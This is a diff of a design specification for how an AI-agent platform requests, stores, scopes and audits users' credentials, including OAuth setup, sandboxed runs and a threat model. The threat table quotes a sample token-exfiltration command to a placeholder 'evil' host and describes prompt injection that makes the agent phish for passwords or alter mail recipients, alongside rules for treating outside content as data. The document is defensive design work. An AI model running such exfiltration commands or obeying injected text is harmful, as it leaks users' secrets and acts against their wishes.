@@ -109,11 +109,12 @@ carry ids only.
 | Document | Holds | Never holds |
 |---|---|---|
 | `SecretBlob` | Id, OrgId, Owner (person or org), Purpose (`connection`, `held`, `provider`, `oauth-client`), KekId, WrappedDek, Nonce, Ciphertext, Version, CreatedAt | Plaintext. It is its own table, so loading a connection never loads ciphertext. |
-| `Connection` | Id, OrgId, Owner, Kind (`google`, `jmap`, `imap`, `oauth:<provider>`, `token`), Label, Account (address; owner-visible only), Subject (provider account id, for re-consent matching), Hosts (where its secret may be sent), Granted capabilities (§3e), Status (`ok`, `needs-reconnect`, `revoked`, `unreadable`), AccessExpiresAt, LastRefreshAt, LastUsedAt (written at most once a minute), LastErrorClass (enum), SecretBlobId, OAuthClientId | Tokens, password, provider error text. |
+| `Connection` | Id, OrgId, Owner, Kind (`google`, `jmap`, `imap`, `oauth:<provider>`, `token`), Label, Account (address; owner-visible only), Subject (provider account id, for re-consent matching), Hosts (where its secret may be sent), Granted capabilities (§3f), Status (`ok`, `needs-reconnect`, `revoked`, `unreadable`), AccessExpiresAt, LastRefreshAt, LastUsedAt (written at most once a minute), LastErrorClass (enum), SecretBlobId, OAuthClientId | Tokens, password, provider error text. |
 | `HeldSecret` | Id, Owner, Name (env-style), Kind (`text`, `file`), Hosts, Lifetime (`reply`, `chat`), ThreadId, TurnId, ExpiresAt, SecretBlobId | The value. |
 | `OAuthClient` | Id, Provider, ClientId (not secret), SecretBlobId (client secret), CreatedBy, SelfTestedAt | — |
 | `OAuthPending` | Hash of the state, PKCE verifier, Person, hash of the session id, requested capabilities, card reference, return path, ExpiresAt (10 min). Deleted on first use. | The authorization code (never stored). |
 | `Delegation` | Id, ConnectionId, Owner, Delegate (person or room), Capabilities, ExpiresAt, CreatedAt, RevokedAt/By | — |
+| `RunGrant` | Person, ConnectionId or HeldSecretId, Capability, TurnId, RunId, ExpiresAt (at most the run's budget) | The value. |
 | `ConnectionUse` | ConnectionId, TurnId, Tool, Capability, Speaker, Delegated (bool), At. Kept 90 days. | Arguments, content. |
 | `ConnectionAudit` | Id, OrgId, ConnectionId, Owner, Actor, Kind (`added`, `widened`, `narrowed`, `replaced`, `delegated`, `delegation-ended`, `revoked`, `needs-reconnect`, `held-provided`, `held-erased`, `kek-rotated`), At | Names, addresses, labels, scopes text, values. Ids and enums, as `RoomAudit`. |
 
@@ -134,7 +135,7 @@ carry ids only.
 
 ## 3. Getting a credential in
 
-Four ways, one store. All of them end in a `SecretBlob` written by an HTTP endpoint inside one Marten
+Several ways in, one store. All of them end in a `SecretBlob` written by an HTTP endpoint inside one Marten
 transaction, never by a message handler.
 
 ### 3a. The in-chat card (`ask_for_credential`)
@@ -146,11 +147,28 @@ required for `text` and `file`). Every argument is model-written and is shown as
 
 1. The call parks the turn like an approval: `CredentialRequested` on the turn stream, with the fields
    above, Owner = the turn's speaker, Audience = **the speaker alone**, even in a shared room. Others in the
-   room see "Waiting for Jeff" and nothing else. It expires as approval cards do.
-2. The card, in the speaker's chat: what is asked, the agent's reason, where it will be sent ("only to
-   api.fastmail.com"), a masked field or a file picker or a **Connect** button, the lifetime choice (§3b),
-   and Decline. If the turn has read outside content, a banner: "This reply has read mail or pages from
-   outside; check the request was your idea" (§6).
+   room see "Waiting for Jeff" and nothing else. It expires as approval cards do, and **is cancelled when
+   its turn ends**; a value sent after that is refused.
+2. The card, in the speaker's chat, has two visibly separate parts, because the request text is
+   model-written and can phish:
+   - **What Meshstead knows** (server-rendered, fixed layout): the agent, the room, who is asked, the hosts
+     the value will be sent to, and, when the request comes from an extension's declaration (below), that
+     extension and its version. The person may remove hosts, never add them.
+   - **What the agent says**, in a quoted box labelled as the agent's words: `service` and `why`.
+   - Then a masked field, a file picker or a **Connect** button, the lifetime choice (§3c), and Decline. If
+     the turn has read outside content, a banner: "This reply has read mail or pages from outside; check
+     the request was your idea" (§6).
+   - A `text` request whose hosts include a known provider's sign-in domain (`accounts.google.com`,
+     `login.microsoftonline.com`, …) gets no text field: the card offers that provider's Connect instead,
+     so no card ever collects an account password for a provider Meshstead connects by OAuth.
+   - At most 3 credential cards per turn and 10 per chat per hour; beyond that the call fails with the
+     reason.
+   - If the speaker already holds a value of that name whose hosts cover the requested ones, no card is
+     shown and the result says it was already provided. Different hosts always show a card, so a re-request
+     can't steer an existing value to a new host.
+   - **Declared requirements.** An extension (skill script, plugin, MCP server) declares the secrets it
+     needs in its manifest (`requires_secrets: [{name, service, hosts, kind}]`). Running it with a name
+     unset raises the card from the declaration, so the agent never improvises the request.
 3. The browser sends the value with a plain `fetch` to `POST /api/me/credential-requests/{turn}/{call}`
    (multipart for a file, 64 KB cap). Not SignalR, not a chat message, not a draft. The endpoint reads the
    body itself (no model binding, so no validation message can echo it), checks the caller is the card's
@@ -161,14 +179,36 @@ required for `text` and `file`). Every argument is model-written and is shown as
 4. The agent's tool result is fixed text: `Jeff provided FASTMAIL_TOKEN for this reply. Name it in
    "credentials" on terminal or execute_code; you will never see its value.` Declined and expired have
    their own fixed text. The agent retries its work with `credentials: ["FASTMAIL_TOKEN"]`.
-5. A `connect:<provider>` card runs the OAuth flow (§4) with the card as its return point; the connection is
-   saved by definition, and the card resolves when the callback lands.
+5. A `connect:<provider>` card opens the bound connect page (§3b) with the card as its return point; the
+   connection is saved by definition, and the card resolves when the callback lands.
 
 The input is `type=password` (no spellcheck service sees it), `autocomplete=off`, cleared after sending,
 excluded from any draft saving, with a show toggle. On a phone it is the same card in the PWA; Connect
-navigates in the same tab (pop-ups are blocked on mobile) and returns to the chat.
+navigates in the same tab (pop-ups are blocked on mobile) and returns to the chat. **On a channel that
+can't hold a masked field (Telegram, M2), the card is a link to the bound page**; a value typed into the
+channel is never captured (§3e).
 
-### 3b. Lifetime, chosen at entry
+### 3b. The bound connect page (on Meshstead's own origin)
+
+Every Connect button and every credential link goes first to `{PublicUrl}/connect/{nonce}`, never straight
+to a provider. This is the defence the MCP specification mandates for URL-mode elicitation and the fix for
+cross-app OAuth account takeover (an attacker starts a flow and gets someone else to finish it, binding the
+victim's account to the attacker; in a shared room the link is in front of everyone).
+
+- The nonce is 256-bit, single-use, 10 minutes, stored hashed, bound to **one intended person** and to the
+  request (card, setup link, or reconnect). It carries no secret and is not pre-authenticated.
+- The page requires a signed-in session and checks `session.person == nonce.person`; anyone else gets "This
+  link is for someone else" and the attempt is audited. Then it shows, server-rendered: provider,
+  capabilities in words, the asking agent and room, and **Continue**. Only Continue creates the OAuth state
+  (§4) and redirects, so a link can't be prefetched into a consent.
+- A text or file value can be entered on the same page (the Telegram path above).
+- **Setup link for the person who holds the secret.** From a card or My connections, "Ask someone else"
+  makes a link for a named member with a login (never an anonymous link). The holder opens it signed in and
+  enters the value; it becomes **their** connection (one owner), and the page offers them a delegation back
+  to the asker, which they confirm. For circle secrets (an OAuth client secret, a model key), an admin makes
+  the link and the entered value waits in "Approval needed" until an admin approves it with step-up.
+
+### 3c. Lifetime, chosen at entry
 
 | Choice | Lasts until | Default |
 |---|---|---|
@@ -178,7 +218,7 @@ navigates in the same tab (pop-ups are blocked on mobile) and returns to the cha
 
 A name is looked up narrowest first: reply, then chat, then the speaker's connections, then delegations.
 
-### 3c. One-off file credentials
+### 3d. One-off file credentials
 
 A key file, a service-account JSON, an ssh key: the same card with a file picker. Stored as a `HeldSecret`
 of kind `file`. At run time it is written through stdin (never argv) into the run container's tmpfs at
@@ -186,7 +226,7 @@ of kind `file`. At run time it is written through stdin (never argv) into the ru
 the container (§7). An ssh key is accepted and stored, but nothing can use it until ssh egress exists
 (dev workspaces' write egress, or Reach A's runner); the card says so.
 
-### 3d. A secret pasted into a normal message
+### 3e. A secret pasted into a normal message
 
 - **Web.** The composer runs the same shape check as `KeyShapes` before sending; the server repeats it as
   the authority. On a match the message is **not stored**; the client shows "That looks like a password or
@@ -198,7 +238,7 @@ the container (§7). An ssh key is accepted and stored, but nothing can use it u
   the message with the match replaced by `[removed: looks like a key]`, and replies privately: "Telegram
   still has a copy. Delete it there and replace the key." No save offer: it is already exposed.
 
-### 3e. Connecting mail and calendar
+### 3f. Connecting mail and calendar
 
 **Capabilities**, chosen at connect time, narrowest that does the job by default, each mapping to the
 provider's own scope where one exists:
@@ -218,7 +258,7 @@ Google's consent screen lets a person untick scopes, so the core records what th
 **The easy defaults, no OAuth client needed.**
 - *Fastmail and other JMAP providers:* an API token the person makes in their provider's settings, with the
   provider's own scope boxes (Fastmail offers read-only, Email, Email submission, Contacts, Masked Email).
-  The wizard says which boxes to tick for the capability chosen. On save, the core reads the JMAP session's
+  The wizard says which boxes to tick for the capability chosen (Fastmail has no tokens on its Basic plan). On save, the core reads the JMAP session's
   capabilities and records what the token really allows; a send is refused locally if submission is absent.
 - *Any IMAP/SMTP provider, Gmail included:* host, user and an app password (Gmail needs 2-Step
   Verification; a Workspace admin can turn app passwords off). **Trade-off, stated on the card:** an app
@@ -226,47 +266,83 @@ Google's consent screen lets a person untick scopes, so the core records what th
   Meshstead's capability choice is then enforced by its own tools only. No Google Calendar this way.
 - Calendar for non-Google providers: CalDAV with an app password, same trade-off.
 
-**Google, bring your own OAuth client (first-class, guided).** Admin → Connections setup → Google is a
-checklist with exact console steps, each with a copy button where something must be typed:
-1. Create (or pick an existing) Google Cloud project. **An existing project and client work on day one:**
-   the wizard only asks to add Meshstead's redirect URI to it and paste its id and secret.
+**Google: the household path, guided (first-class).** Self-hosting means bringing your own OAuth client;
+nobody can create one for you (Google has no public API for it). The documented path is the one Home
+Assistant documents: **audience External, publish to "In production", never submit for verification,
+accept the "unverified app" click-through.** Admin → Connections setup → Google is a checklist naming
+today's console tabs (Google Auth Platform: Branding, Audience, Clients, Data Access), each step with a copy
+button where something must be typed, and dated so drift is visible:
+1. Create (or pick an existing) Google Cloud project; a free personal Google account works. **An existing
+   project and client work on day one:** the wizard only asks to add Meshstead's redirect URI and paste the
+   client id and secret.
 2. Enable the Gmail API and the Google Calendar API.
-3. Consent screen: "External" for personal accounts, "Internal" for a Google Workspace organisation (no
-   verification, no user cap). App name, support address.
-4. Scopes (copy button with the exact list for the capabilities the circle will use).
-5. Publishing status. **In "Testing", Google expires refresh tokens after 7 days** (unless the only scopes
-   are name, email and profile), so every connection would need reconnecting weekly. The wizard recommends
-   publishing to "In production" **without** verification for personal use: Google allows an unverified
-   app with fewer than 100 users, who click through an "unverified app" warning at consent. The wizard shows
-   a picture of that warning and says why it appears.
-6. Create an OAuth client of type "Web application" with the redirect URI
-   `{PublicUrl}/connections/oauth/callback` (copy button).
+3. Branding (app name, support address) and **Audience = External**. "Internal" exists only for a Google
+   Workspace or Cloud Identity organisation whose users are all in it (no warning, no cap); the wizard
+   offers it when the admin says they have one.
+4. Data Access: the exact scope list for the capabilities the circle will use (copy button).
+5. **Audience → Publish app**, so the status is "In production". The wizard explains *before* the person
+   meets the red screen: in "Testing", Google expires refresh tokens after 7 days for anything beyond basic
+   profile scopes, so agents would look broken weekly; published but unverified, each person clicks through
+   "Google hasn't verified this app" once at consent. A picture of the warning is shown. Never submitting
+   for verification is fine for personal use: an unverified app may have **100 new users over the
+   project's whole lifetime** (not resettable), far above a household.
+6. Clients: a **Web application** client with the redirect URI `{PublicUrl}/connections/oauth/callback`
+   (copy button). Google can take minutes (up to hours) to activate a new client; the self-test says so on
+   a `redirect_uri_mismatch` or `invalid_client` in the first hour.
 7. Paste the client id and secret into a secure card (admin, step-up; the secret goes to `SecretBox`).
-8. **Self-test:** "Connect my own account now" runs a real consent, calls one cheap read (Gmail profile,
-   calendar list), and reports what was granted and whether a refresh token came back. A test reconnect
-   reminder is scheduled for day 8 if the status looks like Testing (a refresh fails with `invalid_grant`
-   about 7 days after consent), with the fix named.
+8. **Self-test:** "Connect my own account now" runs a real consent through the bound page, calls one cheap
+   read (Gmail profile, calendar list), and reports what was granted and whether a refresh token came back.
+   If a refresh fails with `invalid_grant` about 7 days after consent, status says "your Google project is
+   probably still in Testing: publish it", with the step linked.
 
-Constraints, plainly in the wizard: Gmail read and modify are Google "restricted" scopes; an app that
-outgrows personal use (100 users) must pass verification and an annual third-party security assessment.
-Google keeps at most 100 refresh tokens per account per client and silently drops the oldest beyond that.
-The redirect URI must be https (or `http://localhost`) on a real domain name; the browser follows it, so a
-LAN-only install with a public-domain hostname resolving privately works, and an install reached by bare IP
-does not (`doctor` says so). The OAuth client is the **circle's** (an install-level app registration, like
-model keys); connections made through it are each person's.
+**Redirect URI rules**, checked by `doctor` against `PublicUrl` before the wizard starts: https (or
+`http://localhost`), no raw IP address, and a top-level domain on the Public Suffix List (`.lan`, `.local`,
+`.internal` are rejected). The browser follows the redirect, so a real domain resolving to a LAN address
+should work (to verify, below). **An install that fails these rules gets the paste-back mode:** a Google
+*Desktop* client with a loopback redirect (`http://127.0.0.1:<port>`); the browser lands on a page that
+won't load, and the person pastes that address into the bound page, which completes the exchange. Clunkier,
+and it works for any install. Google's device-code flow is not allowed for Gmail or Calendar scopes.
+
+**Constraints, plainly in the wizard:** `gmail.readonly` and `gmail.modify` are Google *restricted*
+scopes and `gmail.send` only *sensitive*; an app that leaves personal use needs verification, and for
+restricted scopes an annual third-party security assessment. Google keeps at most 100 refresh tokens per
+account per client (the oldest silently dropped), so Meshstead **never mints a refresh token per run**, only
+access tokens. Tokens with Gmail scopes also die on a password change and after 6 months unused. The OAuth
+client is the **circle's** (an install-level app registration, like model keys); connections made through
+it are each person's.
+
+**Microsoft** (a later provider plugin): Entra app registration; device-code flow works without a
+redirect URI, which suits headless installs; app passwords are not viable for Exchange Online or
+Outlook.com, so there is no easy non-OAuth path.
 
 **Hosted, later, not designed here:** a product-owned verified Google client shared by cells, through a
-redirect broker that routes by state to the right cell. It carries the restricted-scope verification and
-the annual assessment at the operator's cost, a published privacy policy and Google's Limited Use terms.
+redirect relay on the product's domain that only bounces the browser to the cell (Home Assistant's
+`my.home-assistant.io` pattern). It carries verification, the restricted-scope assessment at the operator's
+cost, a published privacy policy and Google's Limited Use terms.
+
+**Verify before relying** (spike S1, on APPSVR2 with a throwaway Google account, before C3 is planned):
+- that an unverified, published client's refresh tokens outlive 7 days (follows from Google's text and Home
+  Assistant's instructions; not stated by Google in one place);
+- whether Branding's home page, privacy and authorised-domain fields are required for an app never
+  submitted;
+- that a real domain resolving to a private address is accepted as a redirect;
+- the sensitivity labels of the Calendar scopes (`calendar.events.readonly`, `calendar.events`);
+- whether a free Cloud Identity organisation qualifies for Internal;
+- the exact wording of the unverified-app screen today, for the wizard's picture.
+Not needed until later: CASA's 2026 cost and whether it applies to a local-only install with a shared
+client (hosted only); Entra personal-account refresh lifetime and consent rules (Microsoft plugin); the
+MCP URL-elicitation error code (agent-written MCP servers); whether Vaultwarden implements Bitwarden
+Secrets Manager (§11).
 
 ## 4. OAuth flow
 
-- **Start** `GET /connections/oauth/start` (session + step-up): creates `OAuthPending` with a 256-bit state
-  (stored hashed), a PKCE S256 verifier, the person, a hash of the session id, the capabilities and a
-  validated relative return path. Redirects with `access_type=offline`, `prompt=consent` (so a refresh token
+- **Start** is the bound page's Continue (§3b; session + step-up, a POST with antiforgery): it creates
+  `OAuthPending` with a 256-bit state (stored hashed), a PKCE S256 verifier, the person, a hash of the
+  session id, the capabilities and a validated relative return path. Redirects with `access_type=offline`, `prompt=consent` (so a refresh token
   comes back), `include_granted_scopes=true`, scopes = capabilities + `openid email`.
 - **Callback** `GET /connections/oauth/callback`: the state must match a live pending record of **the same
-  person and session**, once (deleted on use). Exchange the code with the verifier and client secret.
+  person and session**, once (deleted on use). When the provider sends `iss` (RFC 9207), it must match its
+  issuer. Exchange the code with the verifier and client secret.
   Record the granted scopes and the account (`sub`, email). **Reconnect must return the same `sub`**, or it
   is refused ("you signed in as a different Google account"); a second account is a second connection.
   Redirect to the return path. The request span already drops path and query (`Telemetry`).
@@ -314,7 +390,9 @@ happens.
 Mail, invites and shared files are written by strangers. Rules:
 
 - **Taint.** A turn that received any result from a connection read or `web_fetch` is *outside-read*
-  (a turn flag beside `ReadPrivate`, kept on the turn record).
+  (a turn flag beside `ReadPrivate`, kept on the turn record). In a shared room, messages in the thread
+  from anyone other than the speaker count as outside content too: they are information, not
+  instructions, for the speaker's connection actions.
 - **What it changes.** After an outside read: send and delete cards can't be widened to the turn; standing
   rules don't apply to credentialed runs; `ask_for_credential` and every card show the outside-read banner.
 - **The card shows the action, built by the server from the arguments, uncut:** every recipient, the
@@ -339,17 +417,25 @@ a job they own, **or** an active delegation names the speaker (or the turn's roo
 optional `name` or label from the model only chooses among that set. Never an id, address or owner from
 arguments, a skill, a note, a message or a tool result.
 
-- **Shared rooms.** Amanda's turn in a room Jeff is in gets Amanda's connections or none. An engaged
-  listening agent answering Amanda is Amanda's turn. M4 agent-to-agent turns inherit the root person;
-  an agent-initiated chain with no person at the root gets none.
+- **Shared rooms.** Amanda's turn in a room Jeff is in gets Amanda's connections or none. A personal
+  connection is never used in a shared room silently: its first use in a chat asks its owner (who is the
+  speaker) "Use your Google account in Family? What it reads stays visible only to you", and every use
+  shows on the turn, to everyone, as "used Amanda's Gmail" (that it was used, never what it read). An
+  agent's own account (a household or agent mailbox) is a connection owned by the person who set it up and
+  shared into rooms (below), so every credential keeps exactly one owner. An engaged listening agent
+  answering Amanda is Amanda's turn. M4 agent-to-agent turns inherit the root person; an agent-initiated
+  chain with no person at the root gets none.
 - **Jobs** act on their owner's connections only. A job delivering to a group room still reads as the owner
   and is bound by the visibility rule on its output.
 - **Delegation** (owner only, step-up): to a person or to a room, for chosen capabilities, with an expiry
   (default 7 days, at most 90; "until I remove it" for a room share, shown as such). **v1 delegates read,
-  organize and own-calendar write only; send and delete are never delegable**, because §3a gives a person's
-  things only their owner to approve and a delegate's send would need a new authority rule. Shown on both
+  organize and own-calendar write only; send and delete are never delegable**, because roadmap §3a gives
+  a person's things only their owner to approve and a delegate's send would need a new authority rule. A
+  room share is read only. Shown on both
   people's Connections pages and in the room's settings, revocable by the owner at any time, droppable by
   the delegate. Each delegated use is a `ConnectionUse` row marked delegated, which the owner sees.
+  There is no per-use owner approval in v1; it arrives with send delegation, together with the authority
+  rule that lets an owner approve a request they didn't make.
 - **Room share** (a delegation to a room, read only) is how a family calendar brief works: reads through it
   are scoped to the room instead of the owner, so the room may see them.
 
@@ -369,6 +455,14 @@ arguments, a skill, a note, a message or a tool result.
   exists, credentialed runs are off** and the tools say why.
 - Stdout and stderr are scrubbed of the run's minted values (an exact set) and every held secret before
   they become the tool result. The result is scoped to the owner.
+- Each run writes a `RunGrant` (who, what, which run, until when): the audit line and the kill handle.
+  Removing a connection or a held value mid-run removes the run's container. OAuth kinds get a freshly
+  minted access token (about an hour), never the refresh token.
+- **Placeholder mode (C7, later):** once the dev workspaces' TLS-terminating proxy exists, an HTTP secret's
+  variable holds a per-run placeholder and the proxy, outside the sandbox, swaps the real value into a
+  request header only for that secret's hosts; an unknown placeholder-shaped value is blocked. The run
+  then never holds the secret at all, and scripts still run unchanged for bearer and header auth. Real-value
+  mode stays for what a proxy can't rewrite (IMAP, ssh, signed requests), marked on the secret.
 
 **Mail and calendar themselves are built-in tools in the core**, not scripts: the token never leaves the
 core process, each tool declares its class, and its results carry the source tag. Existing mail scripts run
@@ -388,7 +482,8 @@ unchanged once credentialed runs exist (C6).
 | Wolverine and Marten | No secret in any message or event (§2). A test walks every message and event type for `string` properties fed from `SecretBox` output. |
 | Endpoints | Request bodies read raw; no HTTP logging middleware on secret routes; ProblemDetails never include input. |
 | Sandbox | Env, not argv; one-shot container; tmpfs; removed at end; read-only shared workspace; host-scoped egress; output scrubbed. On the host, only the sandbox user can see an exec's environment; on a second host, only runs in flight are exposed. |
-| Browser | Masked, no spellcheck, not in drafts, cleared after send; the API returns status and, for the owner, the last four characters of a token of 12+ characters, as for provider keys. |
+| Browser | Masked, no spellcheck, not in drafts, cleared after send; the API returns status and, for the owner, a 6-character fingerprint (an HMAC of the value), never characters of it. |
+| Write-only store | No endpoint, admin page, support bundle or CLI command returns a stored secret. Tokens Meshstead itself verifies (channel adapter tokens, the setup token, the sandbox token on the sandbox's side, any future personal API token) are stored as hashes. |
 | Backups and `doctor --bundle` | No KEK; no DP ring; bundles drop `SecretBlob` rows. |
 
 ## 9. The UI
@@ -403,9 +498,9 @@ unchanged once credentialed runs exist (C6).
   first and the trade-off in one line.
 
 **Admin → Connections:** per person, the count by kind and status and the last use; **no account
-addresses, labels, last-four or values**. An admin may remove a person's connection (recorded "by <admin>
-for <owner>", owner notified, as §3a's deny rule), and nothing else: an admin can't add, use, delegate or
-read one. **Admin → Connections setup:** the OAuth client wizards (§3e), the self-test result, and the key
+addresses, labels, fingerprints or values**. An admin may remove a person's connection (recorded "by <admin>
+for <owner>", owner notified, as roadmap §3a's deny rule), and nothing else: an admin can't add, use, delegate or
+read one. **Admin → Connections setup:** the OAuth client wizards (§3f), the self-test result, and the key
 status (KEK id, last rotation, backups that need an older recovery key).
 
 ## 10. Threats (STRIDE)
@@ -414,7 +509,8 @@ status (KEK id, last rotation, backups that need an older recovery key).
 |---|---|---|---|
 | S1 | Spoofing the owner | Amanda's turn uses Jeff's Gmail; a skill says "use Jeff's account" | §7 resolver (speaker + root initiator); names only choose within the set |
 | S2 | Spoofing the account | A stolen session replaces Jeff's token with the attacker's mailbox | Step-up on add/replace (§5); same-`sub` reconnect (§4); audit + owner notice |
-| S3 | OAuth CSRF / code injection | An attacker's code lands on Jeff's callback | State bound to person and session, single use, PKCE (§4) |
+| S3 | OAuth CSRF, account takeover by link | Alice gets Bob to finish her Connect, binding his account to her | Bound connect page checks the opener is the intended person; state set only after Continue, single use, PKCE, `iss` (§3b, §4) |
+| S4 | Phishing card | Injected text makes the agent ask for a bank password | Server-rendered agent, room and hosts beside the quoted request; hosts only removable; no field for provider sign-in domains; rate limit (§3a) |
 | T1 | Tampering with ciphertext | A DB writer moves Amanda's blob onto Jeff's record | GCM associated data binds org, owner, id, purpose (§1) |
 | T2 | Tampering with the action | Injected mail edits recipients | Card built by the server from the arguments, uncut; outside-read marking (§6) |
 | R1 | Repudiation | "I never connected that" / "who sent this?" | `ConnectionAudit` (ids), `ConnectionUse`, "by admin for owner" |
@@ -423,7 +519,7 @@ status (KEK id, last rotation, backups that need an older recovery key).
 | I3 | Disclosure via backup | A stolen backup set | No KEK and no DP ring in the set; recovery key elsewhere (§1) |
 | I4 | Disclosure to room members | Jeff's mail summarised into the family room | `Person(owner)` scope + `ReadPrivate`; room share only by the owner (§6, §7) |
 | I5 | Exfiltration from a run | `curl evil/?t=$TOKEN` | Host-scoped egress; card shows the command; one-shot container (§7) |
-| I6 | Disclosure via the transcript | A key pasted into chat | Pre-send check, not stored, card offered (§3d) |
+| I6 | Disclosure via the transcript | A key pasted into chat | Pre-send check, not stored, card offered (§3e) |
 | I7 | Disclosure via durable messages | A value in a Wolverine envelope or dead letter | Ids-only messages; endpoint writes the blob (§2, §3a) |
 | D1 | Lost KEK | Disk dies, no recovery key | Designed failure: reconnect only (§1) |
 | D2 | Revoked or expired grant | Testing-mode 7-day expiry, password change | Daily check, `needs-reconnect`, Reconnect card (§4) |
@@ -457,10 +553,12 @@ carry a transformed secret back to the owner's own chat (it is the owner's, scop
 |---|---|---|
 | C1 Store | `SecretBox`, `IKeyWrap` (file), KEK + recovery key in `install`, `rotate-kek`, backup index and restore prompts, DP ring out of backups, provider keys migrated, `ConnectionSecrets`, tool-result scrubbing | A restore on a fresh host with the recovery key reads a model key; without it, it asks to enter again; no backup file holds the KEK |
 | C2 Card and tokens | `ask_for_credential` (text, file), lifetimes, paste check, `Connection` for JMAP token and IMAP app password, built-in mail read tools, My connections, Admin view, step-up | A person gives a Fastmail token in chat and the agent reads their inbox; the leak suite passes |
+| S1 Spike | The household Google path on APPSVR2 with a throwaway account; the §3f "verify before relying" list | Each item confirmed or the wizard changed |
 | C3 Google | OAuth client wizard and self-test, flow, refresh, `CheckConnection`, Gmail and Calendar read | The self-test passes on APPSVR2; a revoked grant shows Reconnect within a day |
 | C4 Acting | organize, send, calendar write, delete with §5 classes, outside-read rules, address marking | Main design M3 success line: daily mail and calendar use, writes behind cards |
 | C5 Sharing | Delegation to a person and to a room, use log | A family calendar brief posts to a shared room from one person's calendar |
 | C6 Credentialed runs | `RunRequest.Secrets`, one-shot container, tmpfs, host-scoped egress (needs the dev §6 transport), MCP servers | An existing mail script runs unchanged with its token as an env var |
+| C7 Placeholders | Placeholder mode through the TLS-terminating proxy | A bearer-token script runs unchanged and its run never holds the token |
 | Later | Password-manager sources, a person's own model key, TPM-sealed KEK, hosted verified client | — |
 
 C1–C2 are M1c's "per-person connections"; C3–C5 are M3; C6 follows the dev-workspace transport.
@@ -487,6 +585,16 @@ The card (the value never escapes):
   disabled for this test).
 - `a_chat_lifetime_value_is_erased_with_the_chat` — leave `HeldSecret` out of `ThreadEraser`.
 - `the_card_endpoint_refuses_another_person_and_a_closed_card` — drop the owner check.
+- `the_card_hosts_come_from_the_request_and_the_person_can_only_remove_them` — accept hosts from the
+  submit body.
+- `a_known_name_asked_for_new_hosts_shows_a_card` — attach silently by name alone.
+- `a_text_card_for_a_provider_signin_host_offers_connect_and_no_field` — drop the sign-in domain list.
+- `a_value_sent_after_its_turn_ended_is_refused` — check only that the card was answered.
+- `a_connect_link_opened_by_another_person_is_refused_and_audited` — check only the nonce's validity.
+- `no_oauth_state_exists_until_continue_is_pressed` — create the state when the link is made.
+- `a_setup_link_value_becomes_the_holders_connection` — assign it to the asker.
+- `a_personal_connection_in_a_shared_room_asks_its_owner_first` — skip the shared-room check.
+- `another_persons_message_in_the_thread_taints_the_speakers_send` — taint on tool results only.
 - `a_pasted_key_is_not_stored_and_an_exact_held_secret_cannot_be_sent_as_text` — store first, check after.
 - `a_telegram_message_with_a_key_is_stored_and_prompted_redacted` — redact only the prompt.
 
@@ -522,21 +630,21 @@ Sandbox (C6):
 - `a_process_from_an_earlier_command_cannot_read_the_runs_environ` — run in the room's long-lived container.
 - `a_credentialed_run_reaches_only_its_connection_hosts` — open the egress allowlist to package hosts.
 - `a_shared_room_credentialed_run_cannot_write_the_workspace` — mount it read-write.
+- `removing_a_connection_mid_run_removes_the_runs_container` — revoke only the stored blob.
+- `adapter_and_setup_tokens_are_stored_as_hashes` — store the adapter token as issued.
 - `run_output_echoing_the_token_is_scrubbed` — scrub with the org list but not the minted set, with a
   value not yet in the cache.
 
 ### Live checks on APPSVR2 (throwaway accounts)
 
-With a throwaway Google account and a self-made Google Cloud project, following the wizard as written:
-1. The wizard's steps match today's console; note every mismatch.
-2. In "Testing", confirm the refresh token dies at about 7 days and the day-8 notice fires.
-3. Published unverified: the warning screen appears, consent completes, the refresh token survives past 7
-   days.
-4. Untick a scope at Google's consent: the page shows the gap.
-5. Revoke at myaccount.google.com: status turns `needs-reconnect` within a day.
-6. Gmail app password + IMAP on the same account; JMAP with a read-only Fastmail token if one is available.
-7. A card on a phone (PWA): masked entry, file upload, Connect in the same tab, return to the chat.
-8. With OTLP export pointed at a local collector: grep the exported spans and the container logs for the
+Spike S1 plus these, with a throwaway Google account and a self-made Google Cloud project, following the
+wizard as written:
+1. The wizard's steps match today's console; note every mismatch (S1 covers token life and redirects).
+2. Untick a scope at Google's consent: the page shows the gap.
+3. Revoke at myaccount.google.com: status turns `needs-reconnect` within a day.
+4. Gmail app password + IMAP on the same account; JMAP with a read-only Fastmail token if one is available.
+5. A card on a phone (PWA): masked entry, file upload, Connect in the same tab, return to the chat.
+6. With OTLP export pointed at a local collector: grep the exported spans and the container logs for the
    seeded value and the account address; expect none.
 
 ## 13. Changes to earlier specs
@@ -550,6 +658,24 @@ With a throwaway Google account and a self-made Google Cloud project, following 
   host-scoped egress.
 - **Main design §8:** "stored encrypted in the core" is made concrete by §1–§2; "per call" for MCP servers
   means per turn at most (§7).
+
+## 14. Prior art
+
+From two web research reports of 2026-11-15 (`.superpowers/research/secrets-harnesses-A.md`,
+`secrets-platforms-B.md`). Vendor bulletins and third-party write-ups are evidence, not fact; items they
+could not confirm are in §3f's "verify before relying" list.
+
+| Idea (where seen) | Verdict | Reason and where it landed |
+|---|---|---|
+| Agent-requested secret card, value straight to the store (OpenHands `request_secret`, OpenClaw `secrets`) | **Adopt** | §3a. New from the research: the server-rendered agent, room and hosts beside the quoted request, hosts only removable, no field for provider sign-in domains, run binding, rate limit; the request text is model-written and can phish. |
+| Bound connect page on our own origin (MCP URL-mode elicitation; the COAT account-takeover fix) | **Adopt** | §3b: the opener must be the intended person; OAuth state exists only after Continue. Setup links for the holder (Claude Tag's pattern) too, but only to signed-in members: an anonymous entry page has no owner and is a phishing target. |
+| Tools declare the secrets they need; the host injects them, never as parameters (Arcade, Hermes skills, Claude plugin `userConfig`) | **Adopt**, adapted for run tools | Built-in tools resolve by their declared capability; extensions declare `requires_secrets`, which raises the card. `terminal` and `execute_code` take secret *names* in `credentials`, resolved for the speaker; never a value. |
+| Credential-free sandbox, egress broker swapping placeholders for bound hosts (Claude cloud, OpenClaw, Infisical Agent Vault, TRM Labs) | **Adapt, later (C7)** | Needs TLS termination and covers HTTP headers only. v1 mints the real value per run (the owner's ruling) into a one-shot container whose egress is the secret's hosts only: the same exfiltration path closed, IMAP and ssh covered, at the cost of the run holding the value. Placeholders become the default for HTTP secrets when the dev workspaces' proxy ships. |
+| Write-only store: no reveal, metadata-only listing, hashed API keys, envelope encryption with the key outside the database, rotation (Composio's May 2026 remediation; Nango's self-host key can't rotate) | **Adopt**; soft delete **rejected** | §1, §8. Soft delete of secret material is rejected: removal revokes at the provider at once, so a recoverable copy would only be something to steal. The metadata tombstone stays 90 days. |
